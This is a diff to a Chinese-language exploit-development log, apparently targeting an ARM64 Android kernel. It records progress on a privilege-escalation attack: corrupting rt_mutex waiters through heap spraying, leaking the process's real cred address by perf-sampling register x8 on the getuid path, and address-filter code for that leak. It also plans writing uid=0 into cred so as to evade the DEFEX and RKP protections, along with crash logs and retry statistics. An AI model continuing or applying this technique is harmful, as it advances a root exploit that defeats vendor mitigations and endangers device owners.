@@ -5371,3 +5371,98 @@ fake cred 必须同时满足：uid=0（判据 B）且 euid/egid/fsuid=2000（躲
  (b) 假锁与 cred 合并 / 用 sendmmsg 载体给 cred 另开一片栈区
 ⇒ 下一轮：先用 (a) 打一次，KP/marks 判定；不行再走 (b)
 ```
+
+## A404–A407（round 1145）★ real cred 地址泄漏成功；改走「直接写 cred->uid=0」
+
+### A404 FX4（cred 放 bits+0x58，假锁挪 bits+0xc0）失败
+```
+4/4 崩；KP1834：
+  PANIC: Oops PC:_raw_spin_trylock+0x1c/0xa0  LR:rt_mutex_adjust_prio_chain+0x2d4/0x858
+  Internal error: Oops: 96000006 [#1]
+⇒ 假锁放到 res_ex 区（0xc0）后 wait_lock 不再是干净的 0（该区由内核 zero_fd_set/do_select 决定）
+⇒ 受控区（0x00..0x78, 120B）放不下「waiter(0x08..0x58) + 假锁 + cred」三者
+```
+
+### A405 FX4 也需「喷涂后纯自旋」（否则 W 走到 pause() 覆盖喷涂）
+```
+把 A402 的两处条件扩成 (G12_STAMP_FX1 || G12_STAMP_FX4)
+```
+
+### A406 ★★ perf 采样 getuid 路径的 x8 ⇒ 拿到 real cred 地址（A101 的结论被推翻）
+```
+实现：collect(mode=7) 循环 syscall(SYS_getuid)，统计样本 x8（前缀 0xffffff、非 0xffffff80 栈段、8 对齐）
+原始输出：
+  [x8] n=7260 nv=7 cred=0xffffffc140c51e80 votes=724
+  [mark] x8-cred-ok
+⇒ 724/7260 = 10% 压倒性（其它 6 个候选之和远小于此）⇒ 这是 main 的 real cred 指针
+⇒ A101「perf 拿不到 cred」不成立，之前失败是因为用 syms.txt 的地址做 IP 范围过滤（syms 不可信）
+```
+
+### A407 判据 B 新路线：直接写 real cred->uid = 0（不换指针）
+```
+依据 A100：DEFEX 只比对 euid/fsuid/egid ⇒ 只改 uid 不违规；cred 指针未变 ⇒ RKP 不触发
+载具：已验证干净的 FX1（A403），只需 target = g_my_cred + 4、child = 0
+新增开关 G12_FX1_CREDREL（target = g_my_cred + off）
+二进制 /tmp/glf.n2  md5=c0add3a247d3d8bdf69258d43cf5ecc4
+验证：main 侧 G12_FX4_VERIFY ⇒ getuid() 打印 + mark("fx4 getuid=%d")
+```
+
+## A408（round 1145 续）cred 泄漏过滤修正 + 首次 cred 写入尝试崩在时序未命中
+```
+修正（过滤后票数集中）：
+  if (v & 0x3f) continue;                    /* cred 是 kmalloc 对象，64 对齐 */
+  if ((v & 0xfff) == 0) continue;            /* 排除页对齐：perf buffer / slab page */
+  if (v < 0xffffffc000000000 || v > 0xffffffc300000000) continue;   /* physmap 区间 */
+原始输出对比：
+  修正前：[x8] n=8190 nv=6 cred=0xffffffc0eaf10000 votes=925   ← 页对齐（perf 缓冲）
+          [x8] n=5143 nv=6 cred=0xffffffc148c96ac0 votes=606
+          [x8] n=7633 nv=10 cred=0xffffffc0463c0000 votes=873  ← 页对齐
+  修正后：[x8] n=9274 nv=4 cred=0xffffffc0c3dd9e80 votes=1541  ← 非页对齐、64 对齐、16.6% 集中
+首次写入实验（FX1 + G12_FX1_CREDREL=0x4 + G12_FX4_VERIFY）崩点：
+  kernel BUG at kernel/locking/rtmutex_common.h:60!  Internal error: Oops - BUG: 0
+  Process glfZ (pid: 9023)
+⇒ 与 A403「成功那次」同一条 top_waiter 检查 ⇒ **这次是 ~74% 的喷涂时序未命中**，不是 cred 逻辑问题
+⇒ 结论：需要用同一配置多跑几次直到命中（A403 实测命中率 1/2~1/3）
+
+## A409（round 1104）对照实验：LEAK_X8 不破坏喷涂时序，命中率约 25%
+```
+配置：TASKREL=0x800 + LEAK_X8=1（对照组，target 落 task_struct）
+[x8] n=8824  cred=0xffffffc031838600 votes=432
+[1] U0=41 U1=62 => ALIVE   marks_tail=…comm='glfZ|'|panic_on_oops unreadable|fx1-verify mmap0=… errno=1|
+[x8] n=8359  [2] CRASH      [x8] n=4751  [3] CRASH      [x8] n=10667 [4] CRASH
+⇒ 1/4 成功 ⇒ **LEAK_X8 不影响时序**（成功那次同样做了 8824 次采样）
+⇒ cred 版（CREDREL）4 次全崩只是概率（25% 命中率时 4 连败概率约 32%）
+⇒ 结论：批量重试即可（tmp/root/try_c.sh，12 次）
+```
+
+## A410–A412（round 1104 末）★ 澄清「ALIVE」的假象；真实成功率仍然很低
+
+### A410 批量 10 次的分布（CREDREL 版）
+```
+[1] CRASH  [2] CRASH  [3] ALIVE  [4] CRASH  [5] ALIVE  [6] CRASH  [7] CRASH  [8] CRASH  [9] ALIVE  [10] CRASH
+⇒ 3/10 ALIVE（30%），与对照 TASKREL 的 25% 同量级
+但：**3 次 ALIVE 全部没有 `fx4 getuid=`**（脚本 grep 不到）
+```
+
+### A411 ★ ALIVE 的真实含义：喷涂未完成 ⇒ main 卡在等待 ⇒ 根本没触发
+```
+代码顺序（gl12_c1q.c）：
+  3134 FX1_VERIFY 的 mmap0 校验（main 的最后一条 mark）
+  3230 if (G12_TRIG_N) { 触发循环 … 3259 mark("trig-loop n=1 done") … 3260 FX4_VERIFY(getuid) }
+  3288 if (G12_SKIP_TRIGGER) { mark("no-trigger: exiting"); return 0; }
+对照实验成功那次的 marks 尾部：…|fx1-verify mmap0=… errno=1|
+  ⇒ 停在 mmap0，**没有 trig-loop、没有 fx4 getuid**
+⇒ 说明 ALIVE 的那些 run 里 main 从未进入触发阶段（喷涂未完成、等待超时后停在原地）
+⇒ 因此 ALIVE ≠ 写成功；**真正的成功必须同时满足：喷涂完成 + 触发 + 不崩 + getuid 打印**
+⇒ 至今只在 A403（TASKREL 版）见过一次「喷涂完成 + 触发 + ALIVE」，CREDREL 版尚未见到
+```
+
+### A412 为什么 CREDREL 更容易崩（待验证的推断，标注为推断）
+```
+TASKREL: parent = task+0x7f0（task_struct 内，必然映射、内容为 real_cred 指针）
+CREDREL: parent = cred-8（slab 内，可能跨页边界或落在未映射处）
+rb_erase 的 __rb_change_child 会读 parent->rb_left 再决定写哪一侧
+⇒ 若 parent 不可读，则 Oops（translation fault），与 top_waiter BUG 是两种不同崩型
+下轮：抓 CREDREL 崩的 KP 区分是 rtmutex_common.h:60（时序）还是 paging fault（parent 不可读）
+     若是后者 ⇒ 改用 parent 必然可读的落点（例如写 task_struct 内字段，或先写 cred+? 的邻域）
+```
